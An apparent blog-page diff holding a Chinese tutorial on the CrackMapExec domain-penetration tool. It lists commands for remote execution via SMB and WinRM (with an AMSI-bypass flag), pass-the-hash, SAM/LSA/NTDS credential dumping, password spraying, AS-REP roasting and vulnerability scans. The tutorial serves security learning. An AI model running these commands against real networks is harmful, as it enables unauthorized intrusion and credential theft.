@@ -1,0 +1,712 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>分类: 笔记 | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="工具使用,内网渗透," />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>CrackMapExec 域渗透工具使用</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2023-04-21
+    </span>
+    
+      <span>
+        分类 : 
+          <a href="/categories/%E5%B7%A5%E5%85%B7%E4%BD%BF%E7%94%A8/">
+            工具使用
+          </a>
+      </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="CrackMapExec 域渗透工具使用"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <blockquote>
+<p>提示：文章写完后，目录可以自动生成，如何生成可参考右边的帮助文档</p>
+</blockquote>
+<p>@<a href="%E6%96%87%E7%AB%A0%E7%9B%AE%E5%BD%95">TOC</a></p>
+<hr>
+<h1 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h1><p>最近接触到了这款CrackMapExec 域渗透工具，目前使用感觉是挺不错了，在阅读了该工具在wiki的使用说明之后把一些平时域中需要常用到的命令学习记录了下来。</p>
+<h1 id="一、CrackMapExec-是什么？"><a href="#一、CrackMapExec-是什么？" class="headerlink" title="一、CrackMapExec 是什么？"></a>一、CrackMapExec 是什么？</h1><p>CrackMapExec 也简称cme ，是一款内网域渗透的工具，可以对域进行信息收集或者一些常见域漏洞的探测。</p>
+<h1 id="二、简单使用"><a href="#二、简单使用" class="headerlink" title="二、简单使用"></a>二、简单使用</h1><h2 id="1、获取帮助信息"><a href="#1、获取帮助信息" class="headerlink" title="1、获取帮助信息"></a>1、获取帮助信息</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">CrackMapExec  -h 获取帮助信息</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>可以看到支持使用哪些协议</p>
+<p><img src="/images/csdn/130279040/33f4391a65984c577b522066a3100515.png" alt="在这里插入图片描述"><br>通过使用指定的协议可以获取进一步的帮助信息</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">CrackMapExec smb -h </span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/130279040/7922f9535ff2810ce69e87031c40f996.png" alt="在这里插入图片描述"></p>
+<h2 id="2、smb连接执行命令"><a href="#2、smb连接执行命令" class="headerlink" title="2、smb连接执行命令"></a>2、smb连接执行命令</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">-x 通过cmd.exe 执行命令</span><br><span class="line">-X 通过cmd.exe 调用执行powershell命令</span><br><span class="line">crackmapexec smb 192.168.216.144 -u <span class="string">&#x27;administrator&#x27;</span> -p <span class="string">&#x27;pass1234!&#x27;</span> -x <span class="string">&#x27;whoami&#x27;</span></span><br><span class="line">或者使用ntlm <span class="built_in">hash</span></span><br><span class="line">crackmapexec smb 192.168.216.144 -u <span class="string">&#x27;administrator&#x27;</span> -H <span class="string">&#x27;aad3b435b51404eeaad3b435b51404ee:ff1a0a31d936bc8bf8b1ffc5b244b356&#x27;</span> -x <span class="string">&#x27;whoami&#x27;</span></span><br><span class="line">默认情况下会自动选择登录域，-d可以指定域登录，-x 要执行的命令</span><br><span class="line">CME将按以下顺序执行命令</span><br><span class="line">1.wmiexec：通过WMI执行命令</span><br><span class="line">2.atexe：通过Windows任务调度程序调度任务来执行命令</span><br><span class="line">3.smbexec：通过创建和运行服务来执行命令</span><br><span class="line"></span><br><span class="line">-X <span class="string">&#x27;$PSVersionTable&#x27;</span> 使用查看powershell 版本环境命令 ，--amsi-bypass /path/payload 执行powershell</span><br></pre></td></tr></table></figure>
+
+<h2 id="3、使用winrm执行命令（躲避杀软）"><a href="#3、使用winrm执行命令（躲避杀软）" class="headerlink" title="3、使用winrm执行命令（躲避杀软）"></a>3、使用winrm执行命令（躲避杀软）</h2><p>身份验证成功时将显示（Pwn3d!）</p>
+<p>通过winrm执行命令很多情况下可以绕过一些杀软的拦截</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec wimri 192.168.216.144 -u <span class="string">&#x27;administrator&#x27;</span> -p <span class="string">&#x27;pass1234!&#x27;</span> -x <span class="string">&#x27;whoami&#x27;</span></span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/130279040/4a4925fb164e1bd89e654979ce9c0297.png" alt="在这里插入图片描述"></p>
+<h2 id="4、smb-协议常用枚举功能："><a href="#4、smb-协议常用枚举功能：" class="headerlink" title="4、smb 协议常用枚举功能："></a>4、smb 协议常用枚举功能：</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec smb 192.168.1.0/24 -u UserNAme -p <span class="string">&#x27;PASSWORDHERE&#x27;</span> --<span class="built_in">groups</span>  枚举域组</span><br><span class="line"></span><br><span class="line">crackmapexec smb 192.168.1.0/24 --gen-relay-list relaylistOutputFilename.txt   枚举不需要smb签名的主机</span><br><span class="line"></span><br><span class="line">crackmapexec smb &lt;ip&gt; -u user -p pass -M enum_av   枚举主机上的杀软</span><br><span class="line"></span><br><span class="line">crackmapexec smb 192.168.216.144 -u <span class="string">&#x27;test&#x27;</span> -p <span class="string">&#x27;ppt1234!&#x27;</span>  --shares 列出共享 </span><br><span class="line"></span><br><span class="line"> crackmapexec smb 192.168.216.144 -u <span class="string">&#x27;test&#x27;</span> -p <span class="string">&#x27;ppt1234!&#x27;</span> --sessions 枚举有效sessions</span><br><span class="line"> </span><br><span class="line"> crackmapexec smb 192.168.216.144 -u <span class="string">&#x27;test&#x27;</span> -p <span class="string">&#x27;ppt1234!&#x27;</span> --disks  列出磁盘</span><br><span class="line"> </span><br><span class="line"> crackmapexec smb 192.168.216.144 -u <span class="string">&#x27;test&#x27;</span> -p <span class="string">&#x27;ppt1234!&#x27;</span> --loggedon-users 枚举登录用户</span><br><span class="line"> </span><br><span class="line"> crackmapexec smb 192.168.216.144 -u <span class="string">&#x27;test&#x27;</span> -p <span class="string">&#x27;ppt1234!&#x27;</span> --<span class="built_in">users</span> 枚举域用户</span><br><span class="line"> </span><br><span class="line"> crackmapexec smb 192.168.216.144 -u <span class="string">&#x27;test&#x27;</span> -p <span class="string">&#x27;ppt1234!&#x27;</span> --rid-brute  通过爆破RID枚举用户</span><br><span class="line"> </span><br><span class="line"> crackmapexec smb 192.168.216.144 -u <span class="string">&#x27;test&#x27;</span> -p <span class="string">&#x27;ppt1234!&#x27;</span> --pass-pol 获取域密码策略</span><br><span class="line"> </span><br><span class="line"> crackmapexec smb 192.168.1.0/24 -u UserNAme -p <span class="string">&#x27;PASSWORDHERE&#x27;</span> --local-auth 验证本地用户，并且测试登录</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<h2 id="5、获取凭证-dump-hash"><a href="#5、获取凭证-dump-hash" class="headerlink" title="5、获取凭证 dump hash"></a>5、获取凭证 dump hash</h2><p>当获取到高权限的用户可以使用–sam ,–lsa dump hash</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec wimri 192.168.216.144 -u <span class="string">&#x27;administrator&#x27;</span> -p <span class="string">&#x27;pass1234!&#x27;</span>  --sam/--lsa</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/csdn/130279040/491f86982c11a4d698cbad6e1ca48c25.png" alt="在这里插入图片描述"></p>
+<h2 id="6、导出域ntds"><a href="#6、导出域ntds" class="headerlink" title="6、导出域ntds"></a>6、导出域ntds</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec smb 192.168.216.144 -u <span class="string">&#x27;administrator&#x27;</span> -p <span class="string">&#x27;pass1234!&#x27;</span> --ntds</span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/130279040/2f3848d71359bb944404c653153df138.png" alt="在这里插入图片描述"></p>
+<h2 id="7、密码喷晒"><a href="#7、密码喷晒" class="headerlink" title="7、密码喷晒"></a>7、密码喷晒</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec smb 192.168.1.101 -u user1 user2 user3 -p Summer18   多个用户，一个密码进行喷晒</span><br><span class="line">crackmapexec smb 192.168.1.101 -u /path/to/users.txt -p Summer18    使用users.txt 用户列表文件指定多用户喷晒</span><br><span class="line">crackmapexec smb 192.168.1.101 -u Administrator -p /path/to/passwords.txt   爆破administrator用户密码</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<h2 id="8、文件上传、下载"><a href="#8、文件上传、下载" class="headerlink" title="8、文件上传、下载"></a>8、文件上传、下载</h2><p>上传&#x2F;tmp&#x2F;whoami.txt 文件到 目标主机 \Windows\Temp\whoami.txt<br>–put-file</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">cme smb 172.16.251.152 -u user -p pass --put-file /tmp/whoami.txt \\Windows\\Temp\\whoami.txt   上传文件</span><br></pre></td></tr></table></figure>
+
+<p>文件下载<br>–get-file</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">cme smb 172.16.251.152 -u user -p pass --get-file  \\Windows\\Temp\\whoami.txt /tmp/whoami.txt    下载文件</span><br></pre></td></tr></table></figure>
+
+<h2 id="9、检测主机上是否运行spooler、-webdav-服务"><a href="#9、检测主机上是否运行spooler、-webdav-服务" class="headerlink" title="9、检测主机上是否运行spooler、 webdav 服务"></a>9、检测主机上是否运行spooler、 webdav 服务</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec smb &lt;ip&gt; -u <span class="string">&#x27;user&#x27;</span> -p <span class="string">&#x27;pass&#x27;</span> -M spooler  查看打印机服务</span><br><span class="line">crackmapexec smb &lt;ip&gt; -u <span class="string">&#x27;user&#x27;</span> -p <span class="string">&#x27;pass&#x27;</span> -M webdav   查看webdav服务</span><br></pre></td></tr></table></figure>
+<h2 id="10、枚举域用户"><a href="#10、枚举域用户" class="headerlink" title="10、枚举域用户"></a>10、枚举域用户</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">cme ldap 192.168.1.0/24 -u users.txt -p <span class="string">&#x27;&#x27;</span> -k  </span><br></pre></td></tr></table></figure>
+<h2 id="11、ASREPRoast"><a href="#11、ASREPRoast" class="headerlink" title="11、ASREPRoast"></a>11、ASREPRoast</h2><p>查找不需要 Kerberos 预身份验证的用户查找不需要 Kerberos 预身份验证的用户<br>没有已知域用户密码的情况下：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">cme ldap 192.168.0.104 -u user.txt -p <span class="string">&#x27;&#x27;</span> --asreproast output.txt</span><br></pre></td></tr></table></figure>
+<p>在拥有域内用户权限的情况下</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">cme ldap 192.168.0.104 -u harry -p pass --asreproast output.txt</span><br></pre></td></tr></table></figure>
+<h2 id="12、查找非约束委派账户"><a href="#12、查找非约束委派账户" class="headerlink" title="12、查找非约束委派账户"></a>12、查找非约束委派账户</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">cme ldap 192.168.0.104 -u harry -p pass --trusted-for-delegation</span><br></pre></td></tr></table></figure>
+<h2 id="13、检测ESC8（adcs）漏洞利用"><a href="#13、检测ESC8（adcs）漏洞利用" class="headerlink" title="13、检测ESC8（adcs）漏洞利用"></a>13、检测ESC8（adcs）漏洞利用</h2><p>查看adcs服务器</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec run ldap &lt;ip&gt; -u user -p pass -M adcs</span><br></pre></td></tr></table></figure>
+
+<p>列出证书模板</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec run ldap &lt;ip&gt; -u user -p pass -M adcs -o SERVER-xxxx</span><br></pre></td></tr></table></figure>
+<h2 id="14、通过活动目录收集子网段信息"><a href="#14、通过活动目录收集子网段信息" class="headerlink" title="14、通过活动目录收集子网段信息"></a>14、通过活动目录收集子网段信息</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec ldap &lt;ip&gt; -u &lt;user&gt; -p &lt;pass&gt; -M get-network</span><br><span class="line">crackmapexec ldap &lt;ip&gt; -u &lt;user&gt; -p &lt;pass&gt; -M get-network -o ONLY_HOSTS=<span class="literal">true</span></span><br><span class="line">crackmapexec ldap &lt;ip&gt; -u &lt;user&gt; -p &lt;pass&gt; -M get-network -o ALL=<span class="literal">true</span></span><br></pre></td></tr></table></figure>
+<h2 id="15、查看具有DCsync权限用户"><a href="#15、查看具有DCsync权限用户" class="headerlink" title="15、查看具有DCsync权限用户"></a>15、查看具有DCsync权限用户</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec ldap lab-dc.lab.local -k --kdcHost lab-dc.lab.local -M daclread -o TARGET_DN=<span class="string">&quot;DC=lab,DC=LOCAL&quot;</span> ACTION=<span class="built_in">read</span> RIGHTS=DCSync </span><br></pre></td></tr></table></figure>
+<h2 id="16、收集bloodhound-信息"><a href="#16、收集bloodhound-信息" class="headerlink" title="16、收集bloodhound 信息"></a>16、收集bloodhound 信息</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec ldap &lt;ip&gt; -u user -p pass --bloodhound --ns ip --collection All</span><br></pre></td></tr></table></figure>
+<h2 id="17、通过RDP协议屏幕截图"><a href="#17、通过RDP协议屏幕截图" class="headerlink" title="17、通过RDP协议屏幕截图"></a>17、通过RDP协议屏幕截图</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec rdp &lt;ip&gt; -u &lt;user&gt; -p &lt;password&gt; --screenshot --screentime </span><br></pre></td></tr></table></figure>
+<h2 id="18、扫描zerologo、petitpotam、nopac漏洞"><a href="#18、扫描zerologo、petitpotam、nopac漏洞" class="headerlink" title="18、扫描zerologo、petitpotam、nopac漏洞"></a>18、扫描zerologo、petitpotam、nopac漏洞</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">crackmapexec smb &lt;ip&gt; -u <span class="string">&#x27;&#x27;</span> -p <span class="string">&#x27;&#x27;</span> -M zerologo</span><br><span class="line">crackmapexec smb &lt;ip&gt; -u <span class="string">&#x27;&#x27;</span> -p <span class="string">&#x27;&#x27;</span> -M petitpotam</span><br><span class="line">crackmapexec smb &lt;ip&gt; -u <span class="string">&#x27;user&#x27;</span> -p <span class="string">&#x27;pass&#x27;</span> -M nopac</span><br></pre></td></tr></table></figure>
+
+
+<p>还有其他协议的使用方法，在此没有列出</p>
+
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">https://k1y2lik.github.io/2023/04/21/CrackMapExec%20%E5%9F%9F%E6%B8%97%E9%80%8F%E5%B7%A5%E5%85%B7%E4%BD%BF%E7%94%A8/</a><br>
+        版权声明 : 本博客所有文章仅用于学习，禁止用来进行一切非法用途！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+          <i class="iconfont icon-06tags"></i>标签: 
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
+              #内网渗透
+            </a>
+          </span>
+          
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
+        <a href="/2023/04/21/ntlm%20hash%E5%8A%A0%E5%AF%86%E6%96%B9%E5%BC%8F%E5%AD%A6%E4%B9%A0/" target="_self">ntlm hash加密方式学习</a>
+      </div>
+    
+    
+      <div class="nav-next">
+        下一篇:
+        <a href="/2023/12/15/CVE-2022-26923%20AD%20CS%E5%9F%9F%E6%8F%90%E6%9D%83%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" target="_self">CVE-2022-26923 AD CS域提权漏洞复现</a>
+        <i class="iconfont icon-next"></i>
+      </div>
+    
+  </nav>
+
+  
+    <a href="#comment" class="comment-anchor"></a>
+<div class="comment-title"><i class="iconfont icon-footprint"></i> 留下足迹 <i class="iconfont icon-footprint"></i></div>
+<div id="vcomments"></div>
+
+<script defer>
+  if( true ) {
+    let path = getRealPath()
+    new Valine({
+      el: "#vcomments",
+      appId: "",
+      appKey: "",
+      notify: false,
+      verify: false,
+      avatar: "robohash",
+      placeholder: "正确填写邮箱, 才能及时收到回复哦♪(^∇^*)",
+      path
+    });
+  }
+</script>
+   
+
+  
+    <script defer>
+const valineAPI = (() => {
+  try {
+    AV.init("", "");
+  } catch(error) {}
+  const isExist = (identity) => {
+    identity = identity || getRealPath();
+    let query = new AV.Query('Timer');
+    return new Promise((resolve, reject) => {
+      query.equalTo("identity", identity);
+      query.find().then(results => {
+        resolve(results.length > 0);
+      }, error => reject(error));
+    })
+  }
+
+  const _get = (identity) => {
+    let query = null;
+    if(identity && identity instanceof Array){
+      let querys = [];
+      for(let i = 0; i < identity.length; ++i) {
+        querys[i] = new AV.Query('Timer');
+        querys[i].equalTo('identity', identity[i]);
+      }
+      query = AV.Query.or.apply(null ,querys);
+    } else {
+      identity = identity || getRealPath();
+      query = new AV.Query("Timer");
+      query.equalTo("identity", identity);
+    }
+
+    return new Promise((resolve, reject) => {
+      query.find()
+      .then(results => resolve(results))
+      .catch(error => reject(error))
+    })
+  }
+
+  const create = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let Todo = AV.Object.extend('Timer');
+      let todo = new Todo();
+      todo.set("times", 1);
+      todo.set("identity", identity);
+      todo.save().then(res => resolve(true), error => reject(error));
+    })
+  }
+
+  const update = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let query = new AV.Query('Timer');
+      query.equalTo("identity", identity);
+      query.find().then(todos => {
+        todos.forEach(todo => {
+          todo.set("times", todo.attributes.times + 1);
+        });
+        return AV.Object.saveAll(todos);
+      }).then(todos => resolve(true), error => reject(error));
+    })
+  }
+
+  return {
+    isExist,
+    _get,
+    update,
+    create
+  }
+})()
+
+const calcAndWriteTimes = () => {
+  let isPost = true;
+
+  let timerAllDOM = document.querySelectorAll(".article-timer");
+
+  if(isPost) {
+    let identity = timerAllDOM[0].getAttribute("data-identity");
+    valineAPI.isExist(identity)
+    .then(exist => {
+      if(exist) {
+        return valineAPI.update(identity);
+      }
+      return new Promise(resolve => resolve(true));
+    })
+    .then( succuess => valineAPI._get(identity))
+    .then( result => timerAllDOM[0].innerText = result[0].attributes.times)
+    .catch(error => console.log(error.message))
+    return ;
+  }
+
+  let timerDOMCache = {};
+
+  for(let timerDOM of timerAllDOM) {
+    let identity = timerDOM.getAttribute("data-identity");
+    if(timerDOMCache.hasOwnProperty(identity)){
+      timerDOMCache[identity].dom.push(timerDOM);
+    }else{
+      timerDOMCache[identity] = {
+        dom: [timerDOM],
+        times: undefined
+      };
+    }
+  }
+
+  let identities = Object.keys(timerDOMCache);
+  valineAPI._get(identities).then(results => {
+    for(let result of results) {
+      let {identity, times} = result.attributes;
+      timerDOMCache[identity].times = times;
+      timerDOMCache[identity].dom.map(item => item.innerText = times);
+    }
+    for(let identity of identities) {
+      if(timerDOMCache[identity].times){
+        continue;
+      }
+      timerDOMCache[identity].dom.map(item => item.innerText = 1);
+      valineAPI.create(identity);
+    }
+  }).catch(error => console.log(error.message))
+}
+
+if(true){
+  calcAndWriteTimes();
+}
+</script>
+   
+
+</div>
+
+
+      <footer>
+  <p class="site-info">
+    博客已萌萌哒运行<span id="time-to-now"></span><span class="my-face">(●'◡'●)ﾉ♥</span>
+    <br>
+    
+    <br>
+    
+  </p>
+</footer>
+
+
+
+<script>
+const timeToNowDOM = document.querySelector("#time-to-now");
+const startTimestamp = new Date(2020, 7, 10).getTime();
+
+const updateTimeStr = () => {
+  let offset = parseInt(
+      (new Date().getTime() - startTimestamp) / 1000,
+      10
+    ),
+    day = Math.floor(offset / 86400),
+    hour = Math.floor((offset % 86400) / 3600),
+    minute = Math.floor(((offset % 86400) % 3600) / 60),
+    second = Math.floor(((offset % 86400) % 3600) % 60);
+  timeToNowDOM.innerHTML =
+    day + "天" + hour + "小时" + minute + "分钟" + second + "秒";
+  setTimeout(updateTimeStr, 500);
+}
+
+setTimeout(updateTimeStr, 500);
+</script>
+
+
+      <div class="back-to-top hidden">
+  <span>
+    <i class="iconfont icon-60"></i><span></span>%
+  </span>
+</div>
+
+<script>
+const updateIconToTop = percent => {
+  let dom = document.querySelector(".back-to-top span span");
+  dom.innerText = percent;
+  if(percent < 1) {
+    document.querySelector(".back-to-top").className = "back-to-top hidden";
+  } else {
+    document.querySelector(".back-to-top").className = "back-to-top";
+  }
+}
+
+const handleScoll = () => {
+  let isRunning = false;
+  return () => {
+    if (isRunning) return;
+    isRunning = true;
+    window.requestAnimationFrame(timestamp => {
+      let scrollTop =
+          document.documentElement.scrollTop || document.body.scrollTop,
+        scrollHeight =
+          document.documentElement.scrollHeight ||
+          document.body.scrollHeight,
+        clientHeight =
+          document.documentElement.clientHeight ||
+          document.body.clientHeight;
+      isRunning = false;
+      if (scrollTop <= 1) {
+        updateIconToTop(0);
+        return;
+      }
+      if (scrollTop + clientHeight >= scrollHeight) {
+        updateIconToTop(100);
+      } else {
+        updateIconToTop(parseInt(
+          100 * scrollTop / (scrollHeight - clientHeight),
+          10
+        ));
+      }
+    });
+  };
+}
+
+const backToTop = () => {
+  let scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop,
+    delay = 10,
+    time = 200;
+  if (scrollTop <= 20) {
+    document.documentElement.scrollTop = 0;
+    document.body.scrollTop = 0;
+    return;
+  }
+  let step = Math.ceil(scrollTop * delay / time);
+  let timer = setInterval(() => {
+    scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop;
+    if (scrollTop - step <= 0) {
+      document.documentElement.scrollTop = 0;
+      document.body.scrollTop = 0;
+      clearInterval(timer);
+    } else {
+      document.documentElement.scrollTop = scrollTop - step;
+      document.body.scrollTop = scrollTop - step;
+    }
+  }, delay);
+}
+
+document.addEventListener("scroll", handleScoll(), false);
+
+document.querySelector(".back-to-top").addEventListener("click", backToTop, false);
+
+</script>
+
+    </div>
+
+    
+      <script type="text/javascript" src="//cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.5/MathJax.js?config=TeX-MML-AM_CHTML" async></script>
+<script>
+  (() => {
+    const mathjaxConfig = {
+      showProcessingMessages: false, //关闭js加载过程信息
+      messageStyle: "none", //不显示信息
+      jax: ["input/TeX", "output/HTML-CSS"],
+      tex2jax: {
+        inlineMath: [["$", "$"], ["\\(", "\\)"]], //行内公式选择符
